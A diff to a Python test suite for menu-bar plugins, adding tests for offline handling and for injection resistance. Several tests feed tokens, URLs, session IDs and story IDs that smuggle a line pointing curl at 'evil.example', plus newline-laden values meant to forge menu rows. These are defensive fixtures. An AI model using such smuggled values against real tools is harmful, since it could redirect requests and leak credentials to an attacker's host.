@@ -25,7 +25,8 @@ if args[0] == "-j":
     assert args[1] == "-f"
     now, args = int(time.mktime(time.strptime(args[3], args[2]))), args[4:]
 elif args[0] == "-r":
-    now, args = int(args[1]), args[2:]
+    # Both forms occur in the plugins: an epoch value and a file whose mtime is the reference.
+    now, args = (int(args[1]) if args[1].isdigit() else int(os.stat(args[1]).st_mtime)), args[2:]
 print(time.strftime(args[0][1:].replace("%s", str(now)), time.localtime(now)))
 """
 STAT = """
@@ -236,6 +237,157 @@ class SystemTests(PluginCase):
             self.assertEqual((rows[0], rows[2]), (title, f"Chip: {chip}"))
 
 
+@unittest.skipUnless(shutil.which("jq"), "needs jq")
+class CryptoTests(PluginCase):
+    def curl_swap(self):
+        return [("/usr/bin/curl", str(self.bin / "curl"))]
+
+    def test_empty_response_is_not_a_good_price_or_a_cache_write(self):
+        self.answers("curl", "")
+        rows = self.run_plugin("crypto-price", swap=self.curl_swap())
+        self.assertEqual(rows[:2], ["Crypto ?", "---"])
+        self.assertFalse((self.cache / "crypto-price.json").exists())
+
+    def test_empty_response_keeps_the_last_good_prices(self):
+        payload = json.dumps({"bitcoin": {"usd": 65000.12, "usd_24h_change": 1.234},
+                              "ethereum": {"usd": 3500.5, "usd_24h_change": -2.34}})
+        self.answers("curl", payload)
+        fresh = self.run_plugin("crypto-price", swap=self.curl_swap())
+        self.assertEqual(fresh[0], "BTC +1.2%")
+        self.assertEqual(fresh[2], "Bitcoin: $65,000 · +1.2%")
+
+        self.answers("curl", "")
+        offline = self.run_plugin("crypto-price", swap=self.curl_swap())
+        self.assertEqual(offline[:4], fresh[:4])
+        self.assertTrue(offline[-2].startswith("Offline. Prices from "))
+        self.assertEqual(json.loads((self.cache / "crypto-price.json").read_text()), json.loads(payload))
+
+
+@unittest.skipUnless(shutil.which("jq"), "needs jq")
+class EmptyResponseTests(PluginCase):
+    def curl_swap(self):
+        return [("/usr/bin/curl", str(self.bin / "curl"))]
+
+    def test_github_ci_empty_200_is_an_outage_not_a_blank_row(self):
+        self.answers("curl", "\n200")
+        rows = self.run_plugin("github-ci", swap=self.curl_swap())
+        self.assertEqual(rows, ["CI offline", "---", "GitHub did not answer"])
+
+    def test_github_notifications_empty_200_is_an_outage(self):
+        self.answers("curl", "\n200")
+        rows = self.run_plugin("github-notifications", GITHUB_TOKEN="token", swap=self.curl_swap())
+        self.assertEqual(rows, ["GitHub offline", "---", "GitHub did not answer"])
+
+    def test_stocks_empty_response_is_not_a_list_of_unknown_symbols(self):
+        self.answers("curl", "")
+        rows = self.run_plugin("stocks-watch", swap=self.curl_swap())
+        self.assertEqual(rows, ["Stocks offline", "---", "Yahoo Finance did not answer (offline, or too many requests)"])
+
+    def test_daylight_empty_forecast_is_an_outage(self):
+        self.command("curl", """import sys
+if '-G' in sys.argv[1:]:
+    print('{\"results\":[{\"latitude\":52.5,\"longitude\":13.4,\"name\":\"Berlin\",\"country\":\"Germany\"}]}')
+""")
+        rows = self.run_plugin("daylight", DAYLIGHT_LOCATION="Berlin", swap=self.curl_swap())
+        self.assertEqual(rows, ["Daylight offline", "---", "Open-Meteo did not answer"])
+
+
+@unittest.skipUnless(shutil.which("jq"), "needs jq")
+class GitHubTokenTests(PluginCase):
+    def test_token_cannot_inject_curl_config(self):
+        for plugin, reply, title, url_count in [
+            ("github-ci", '{"workflow_runs":[]}', "CI none", 2),
+            ("github-notifications", "[]", "GitHub 0", 1),
+        ]:
+            with self.subTest(plugin=plugin):
+                seen = self.root / f"seen-{plugin}"
+                self.command("curl", """import os, sys
+open(os.environ["SEEN"], "w").write(sys.stdin.read())
+sys.stdout.write(os.environ["REPLY"] + "\\n200")
+""")
+                token = 'abc"\nurl = "https://evil.example'
+                rows = self.run_plugin(plugin, GITHUB_TOKEN=token, SEEN=str(seen), REPLY=reply,
+                                       swap=[("/usr/bin/curl", str(self.bin / "curl"))])
+                self.assertEqual(rows[0], title)
+                config = seen.read_text(encoding="utf-8")
+                lines = config.splitlines()
+                self.assertEqual(len(lines), url_count)
+                for line in lines:
+                    self.assertTrue(line.startswith("header = ") or line.startswith('url = "https://api.github.com/'), line)
+                self.assertNotIn(token, "\n".join(rows))
+
+
+@unittest.skipUnless(shutil.which("jq"), "needs jq")
+class PiHoleTests(PluginCase):
+    def test_url_cannot_inject_curl_config_or_rows(self):
+        self.command("curl", """import os, sys
+with open(os.environ["SEEN"], "a") as out:
+    out.write(sys.stdin.read() + "\\nCALL\\n")
+""")
+        url = 'http://pi.hole"\nurl = "https://evil.example'
+        rows = self.run_plugin("pihole-stats", PIHOLE_URL=url, SEEN=str(self.root / "seen"),
+                               swap=[("/usr/bin/curl", str(self.bin / "curl"))])
+        self.assertEqual(rows[0], "Pi-hole offline")
+        self.assertEqual(len(rows), 3)
+        lines = (self.root / "seen").read_text(encoding="utf-8").splitlines()
+        self.assertEqual(len([line for line in lines if line.startswith("url = ")]), 1)
+        self.assertNotIn('url = "https://evil.example/admin/api.php?summaryRaw&auth="', lines)
+
+    def test_session_id_cannot_inject_curl_config(self):
+        self.command("curl", r"""import os, sys, json
+args, data = sys.argv[1:], sys.stdin.read()
+with open(os.environ["SEEN"], "a") as out:
+    out.write(json.dumps([args, data]) + "\n")
+if "--data-binary" in args:
+    out = json.dumps({"session": {"sid": "abc\"\nurl = \"https://evil.example"}})
+elif any("blocking" in arg for arg in args):
+    out = '{"blocking":true}'
+elif any("summary" in arg for arg in args):
+    out = '{"queries":{"blocked":1,"total":2,"percent_blocked":50}}'
+else:
+    out = ""
+sys.stdout.write(out)
+""")
+        rows = self.run_plugin("pihole-stats", PIHOLE_URL="http://pi.hole", PIHOLE_TOKEN="password",
+                               SEEN=str(self.root / "seen"), swap=[("/usr/bin/curl", str(self.bin / "curl"))])
+        self.assertEqual(rows[0], "Blocked 1")
+        records = [json.loads(line) for line in (self.root / "seen").read_text(encoding="utf-8").splitlines()]
+        for args, data in records:
+            if "-K" in args:
+                self.assertEqual(len(data.splitlines()), 1)
+                self.assertTrue(data.startswith("header = "))
+
+
+@unittest.skipUnless(shutil.which("jq"), "needs jq")
+class HackerNewsTests(PluginCase):
+    def test_non_numeric_story_ids_never_reach_curl_config(self):
+        self.command("curl", """import os, sys, json
+args = sys.argv[1:]
+if any("topstories" in arg for arg in args):
+    print(json.dumps(["1\\nurl = \\\"https://evil.example"]))
+else:
+    with open(os.environ["SEEN"], "a") as out:
+        out.write(sys.stdin.read())
+""")
+        rows = self.run_plugin("hackernews", SEEN=str(self.root / "seen"), swap=[("/usr/bin/curl", str(self.bin / "curl"))])
+        self.assertEqual(rows, ["HN offline", "---", "Hacker News did not answer"])
+        self.assertFalse((self.root / "seen").exists())
+
+    def test_numeric_story_ids_still_render(self):
+        self.command("curl", """import sys, json
+args = sys.argv[1:]
+if any("topstories" in arg for arg in args):
+    print(json.dumps([1, 2]))
+else:
+    print(json.dumps({"id": 1, "title": "One | test", "score": 10, "url": "https://example.com/1"}) +
+          "\\n" + json.dumps({"id": 2, "title": "Two", "score": 5, "url": "https://example.com/2"}))
+""")
+        rows = self.run_plugin("hackernews", swap=[("/usr/bin/curl", str(self.bin / "curl"))])
+        self.assertEqual(rows, ["HN 10", "---", "One · test · 10 points · 0 comments | href=https://example.com/1",
+                                "Two · 5 points · 0 comments | href=https://example.com/2",
+                                "Open Hacker News | href=https://news.ycombinator.com/"])
+
+
 FEED = """<?xml version="1.0" encoding="%s"?>
 <rss version="2.0"><channel><title>Café Zürich</title><item><title>5 &lt; 6 &amp; Größe &gt; "Maß"</title>
 <link>https://example.com/1</link><pubDate>Mon, 21 Dec 2026 10:00:00 EST</pubDate></item></channel></rss>"""
@@ -309,6 +461,28 @@ class WebTests(PluginCase):
         query = self.run_plugin("json-api", JSON_API_URL=f"http://{self.host}/v.json?filter[status]=ok&in={{a,b}}", JSON_API_PATH="a.b")
         self.assertEqual(query[0], "21.5", "brackets and braces in the URL are not a curl pattern")
         self.assertEqual(value("a.none"), ["JSON ?", "---", "Path: a.none", f"No value at that path in http://{self.host}/v.json"])
+
+    def test_json_null_is_a_value_not_a_missing_path(self):
+        Site.pages = {"/v.json": b'{"a":null,"items":[null]}'}
+        for path in ("a", "items.0"):
+            with self.subTest(path=path):
+                rows = self.run_plugin("json-api", JSON_API_URL=f"http://{self.host}/v.json", JSON_API_PATH=path)
+                self.assertEqual(rows[:3], ["null", "---", "Value: null"])
+
+    def test_json_unit_cannot_inject_rows(self):
+        Site.pages = {"/v.json": b'{"value":21.5}'}
+        rows = self.run_plugin("json-api", JSON_API_URL=f"http://{self.host}/v.json", JSON_API_PATH="value",
+                               JSON_API_UNIT="units\n---\ninjected | href=https://evil")
+        self.assertEqual(rows, ["21.5units --- injected / href=https://evil", "---",
+                                "Value: 21.5units --- injected / href=https://evil", "Path: value",
+                                f"URL: http://{self.host}/v.json"])
+
+    def test_json_path_cannot_inject_rows(self):
+        Site.pages = {"/v.json": b'{"value":21.5}'}
+        rows = self.run_plugin("json-api", JSON_API_URL=f"http://{self.host}/v.json",
+                               JSON_API_PATH="missing\n---\ninjected | href=https://evil")
+        self.assertEqual(rows, ["JSON ?", "---", "Path: missing --- injected / href=https://evil",
+                                f"No value at that path in http://{self.host}/v.json"])
 
 
 @unittest.skipUnless(shutil.which("node"), "needs Node.js")
